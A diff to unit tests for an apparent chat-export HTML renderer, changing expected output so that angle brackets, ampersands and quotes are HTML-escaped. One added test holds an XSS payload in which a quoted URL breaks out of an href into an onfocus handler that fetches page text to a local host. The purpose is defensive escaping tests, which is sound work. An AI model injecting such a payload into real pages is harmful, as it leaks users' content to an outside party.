@@ -137,7 +137,7 @@ class AndroidAttachmentTest(unittest.TestCase):
         message = make_message(chat=self.chat, content="<Media omitted>")
 
         self.assertFalse(message.has_attachment)
-        self.assertEqual(message.cleaned_content, "[Media omitted]")
+        self.assertEqual(message.cleaned_content, "&lt;Media omitted&gt;")
 
     def test_parentheses_in_normal_text_are_not_attachments(self):
         message = make_message(chat=self.chat, content="Meet at the cafe (the one near the park)")
@@ -158,7 +158,7 @@ class AndroidAttachmentTest(unittest.TestCase):
         message = make_message(chat=self.chat, content="<attached: agenda.pdf>")
 
         self.assertFalse(message.has_attachment)
-        self.assertEqual(message.cleaned_content, "[attached: agenda.pdf]")
+        self.assertEqual(message.cleaned_content, "&lt;attached: agenda.pdf&gt;")
 
 
 class IOSAttachmentTest(unittest.TestCase):
@@ -208,24 +208,24 @@ class IOSAttachmentTest(unittest.TestCase):
         self.assertEqual(message.attachment_name, filename)
         self.assertEqual(message.cleaned_content, "")
 
-    def test_attachment_missing_from_zip_is_shown_in_brackets(self):
+    def test_attachment_missing_from_zip_is_escaped(self):
         chat = make_chat(is_ios=True, has_media=False, attachments_in_zip=frozenset())
 
         message = make_message(chat=chat, content=f"<attached: {self.photo}>")
 
         self.assertFalse(message.has_attachment)
-        self.assertEqual(message.cleaned_content, f"[attached: {self.photo}]")
+        self.assertEqual(message.cleaned_content, f"&lt;attached: {self.photo}&gt;")
 
     def test_android_marker_is_ignored_for_ios_chat(self):
         message = make_message(chat=self.chat, content=f"{self.photo} (file attached)")
 
         self.assertFalse(message.has_attachment)
 
-    def test_angle_brackets_in_normal_text(self):
+    def test_angle_brackets_are_escaped(self):
         message = make_message(chat=self.chat, content="3 < 5 > 2")
 
         self.assertFalse(message.has_attachment)
-        self.assertEqual(message.cleaned_content, "3 [ 5 ] 2")
+        self.assertEqual(message.cleaned_content, "3 &lt; 5 &gt; 2")
 
 
 class ContentCleaningTest(unittest.TestCase):
@@ -257,6 +257,20 @@ class ContentCleaningTest(unittest.TestCase):
 
         self.assertIn('<a href="https://a.example" target="_blank">https://a.example</a><br>next line', message.cleaned_content)
 
+    def test_quoted_url_cannot_break_out_of_href(self):
+        payload = (
+            'https://example.com/"autofocus/onfocus="fetch(\'http://127.0.0.1:8791/?d=\'+'
+            "encodeURIComponent(document.body.innerText))"
+        )
+        message = make_message(content=payload)
+
+        self.assertEqual(message.cleaned_content.count("<a "), 1)
+        self.assertIn(
+            'href="https://example.com/&quot;autofocus/onfocus=&quot;fetch(',
+            message.cleaned_content,
+        )
+        self.assertNotIn('onfocus="', message.cleaned_content)
+
     def test_plain_words_are_not_urls(self):
         message = make_message(content="example.org is not linked")
 
@@ -284,10 +298,10 @@ class ContentCleaningTest(unittest.TestCase):
 
         self.assertEqual(message.cleaned_content, "padded")
 
-    def test_ampersand_and_quotes_are_kept(self):
+    def test_ampersand_and_quotes_are_escaped(self):
         message = make_message(content='Tom & "Jerry"')
 
-        self.assertEqual(message.cleaned_content, 'Tom & "Jerry"')
+        self.assertEqual(message.cleaned_content, "Tom &amp; &quot;Jerry&quot;")
 
     def test_emoji_content_is_preserved(self):
         message = make_message(content="Party 🎉🎂")
